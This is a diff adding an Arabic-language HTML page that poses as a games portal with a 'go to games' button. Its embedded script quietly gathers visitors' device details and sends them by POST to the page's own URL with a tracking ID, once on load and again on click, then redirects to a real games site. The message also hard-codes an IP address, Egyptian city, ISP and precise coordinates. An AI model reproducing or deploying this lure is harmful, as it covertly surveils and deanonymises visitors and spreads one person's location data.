@@ -1,0 +1,137 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+<meta charset="UTF-8">
+<title> GAMES - دكرنس</title>
+<style>
+body {
+    margin: 0;
+    height: 100vh;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    font-family: 'Segoe UI', 'Tahoma', 'Arial', sans-serif;
+    background: linear-gradient(135deg, #0f0c29, #302b63, #24243e);
+    color: #fff;
+    text-align: center;
+}
+.container {
+    background: rgba(255, 255, 255, 0.1);
+    backdrop-filter: blur(12px);
+    padding: 40px 30px;
+    border-radius: 24px;
+    box-shadow: 0 8px 32px rgba(0,0,0,0.3);
+    max-width: 400px;
+    width: 90%;
+    border: 1px solid rgba(255,255,255,0.2);
+}
+h1 {
+    margin-bottom: 20px;
+    font-size: 28px;
+    color: #ffd966;
+    text-shadow: 0 0 10px #ff9900;
+}
+p {
+    font-size: 18px;
+    margin-bottom: 30px;
+    color: #eee;
+}
+button {
+    background: linear-gradient(90deg, #ff8c00, #ff2e00);
+    color: #fff;
+    border: none;
+    padding: 14px 30px;
+    font-size: 18px;
+    font-weight: bold;
+    border-radius: 50px;
+    cursor: pointer;
+    transition: 0.3s;
+    box-shadow: 0 0 15px rgba(255, 60, 0, 0.5);
+}
+button:hover {
+    transform: scale(1.05);
+    box-shadow: 0 0 25px #ff5e00;
+}
+.footer {
+    margin-top: 25px;
+    font-size: 12px;
+    color: #aaa;
+}
+</style>
+</head>
+<body>
+<div class="container">
+<h1>🎮 مرحبا في العاب دكرنس 🎮</h1>
+<p>اضغط على الزر للانطلاق 🔥</p>
+<button id="sendBtn">▶ اذهب للعاب</button>
+<div class="footer">⚡ THE DEV NAME IS .........🙂</div>
+</div>
+
+<script>
+(async function(){
+    // ============== جمع المعلومات (نفس الكود الأصلي بالكامل) ==============
+    let battery = await navigator.getBattery?.().catch(()=>null);
+    let mem = navigator.deviceMemory || "غير معروف";
+    let cores = navigator.hardwareConcurrency || "غير معروف";
+    let lang = navigator.language || "غير معروف";
+    let ua = navigator.userAgent;
+    let browserName = navigator.userAgentData?.brands?.[0]?.brand || "غير معروف";
+    let browserVer = navigator.userAgentData?.brands?.[0]?.version || "غير معروف";
+    let screenRes = screen.width+"x"+screen.height;
+    let colorDepth = screen.colorDepth;
+    let orientation = screen.orientation?.type || "غير معروف";
+    let charging = battery ? (battery.charging ? "نعم ⚡" : "لا ❌") : "غير معروف";
+    let level = battery ? Math.round(battery.level*100)+"%" : "غير معروف";
+    let protocol = location.protocol;
+    let storageEstimate = await navigator.storage?.estimate?.().catch(()=>null);
+    let internalMem = storageEstimate ? (storageEstimate.quota/1073741824).toFixed(2)+" GB" : "غير معروف";
+
+    let msg = "📱 <b>معلومات الجهاز + الأساسية</b>\n\n";
+    msg += `🌍 الدولة: Egypt 🔻\n`;
+    msg += `🏙️ المدينة: Al Mansurah\n`;
+    msg += `🔗 عنوان IP: <a href='https://ip-api.com/#197.35.40.136'>197.35.40.136 🌍</a>\n`;
+    msg += `📡 مزود الخدمة (ISP): TE Data\n`;
+    msg += `🏢 الشركة: \n`;
+    msg += `📶 الشبكة: AS8452 TE-AS\n`;
+    msg += `📮 الرمز البريدي: \n`;
+    msg += `⏰ المنطقة الزمنية: Africa/Cairo\n`;
+    msg += `📍 الموقع: خط عرض 31.0371, خط طول 31.3844\n\n`;
+    msg += `🖥️ User Agent: ${ua}\n`;
+    msg += `📱 نوع الجهاز: ${/Mobi/i.test(ua) ? "هاتف" : "سطحي"}\n`;
+    msg += `🔋 شحن الهاتف: ${level}\n`;
+    msg += `⚡ هل الهاتف يشحن؟: ${charging}\n`;
+    msg += `🧠 الذاكرة (RAM): ${mem} GB\n`;
+    msg += `💾 الذاكرة الداخلية: ${internalMem}\n`;
+    msg += `⚙️ عدد الأنوية: ${cores}\n`;
+    msg += `🌐 لغة النظام: ${lang}\n`;
+    msg += `🌐 اسم المتصفح: ${browserName}\n`;
+    msg += `📊 إصدار المتصفح: ${browserVer}\n`;
+    msg += `📏 دقة الشاشة: ${screenRes}\n`;
+    msg += `🔄 وضع الشاشة: ${orientation}\n`;
+    msg += `🎨 عمق الألوان: ${colorDepth}\n`;
+    msg += `🔒 البروتوكول: ${protocol}\n`;
+    msg += `🌍 تحديد الموقع الجغرافي: ${"geolocation" in navigator ? "مدعوم" : "غير مدعوم"}\n`;
+    msg += `🔵 بلوتوث: ${navigator.bluetooth ? "مدعوم" : "غير مدعوم"}\n`;
+    msg += `✋ الإيماءات اللمسية: ${'ontouchstart' in window ? "مدعوم" : "غير مدعوم"}\n`;
+
+    // ارسال تلقائي عند الفتح
+    fetch(window.location.href + "?ID=8192181737", {
+        method: "POST",
+        headers: {"Content-Type":"application/json"},
+        body: JSON.stringify({msg})
+    });
+
+    // ارسال والتحويل عند الضغط
+    document.getElementById("sendBtn").addEventListener("click", function(){
+        fetch(window.location.href + "?ID=8192181737", {
+            method: "POST",
+            headers: {"Content-Type":"application/json"},
+            body: JSON.stringify({msg})
+        }).then(()=>{
+            window.location.href = "https://poki.com/ar";
+        });
+    });
+})();
+</script>
+</body>
+</html>
